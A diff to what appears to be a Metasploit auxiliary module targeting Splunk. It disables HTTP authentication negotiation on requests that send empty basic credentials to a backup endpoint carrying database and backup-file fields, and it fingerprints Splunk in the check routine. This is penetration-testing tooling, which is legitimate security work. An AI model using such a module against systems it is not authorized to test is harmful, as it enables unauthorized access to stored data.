@@ -72,7 +72,8 @@ class MetasploitModule < Msf::Auxiliary
   def check
     # Identify the product first: a generic HTTP 400 or catch-all 200 from an
     # unrelated server must not be reported as a vulnerable Splunk instance.
-    res = send_request_cgi('method' => 'GET', 'uri' => normalize_uri(target_uri.path, 'en-US', 'account', 'login'))
+    res = send_request_cgi('method' => 'GET', 'uri' => normalize_uri(target_uri.path, 'en-US', 'account', 'login'),
+                           'username' => nil, 'password' => nil, 'preferred_auth' => 'None')
     return Exploit::CheckCode::Unknown('Connection failed') unless res
 
     splunk = res.body.to_s.include?('Splunk') || res.headers.to_s.include?('Splunk')
@@ -86,6 +87,11 @@ class MetasploitModule < Msf::Auxiliary
       'uri' => backup_uri,
       'ctype' => 'application/json',
       'authorization' => basic_auth('', ''),
+      # Explicitly disable authentication negotiation: framework-wide
+      # HttpUsername/HttpPassword values must not be retried on a challenge.
+      'username' => nil,
+      'password' => nil,
+      'preferred_auth' => 'None',
       'data' => '{}'
     })
 
@@ -136,6 +142,9 @@ class MetasploitModule < Msf::Auxiliary
       'uri' => backup_uri,
       'ctype' => 'application/json',
       'authorization' => basic_auth('', ''),
+      'username' => nil,
+      'password' => nil,
+      'preferred_auth' => 'None',
       'data' => {
         'database' => database,
         'backupFile' => backup_file
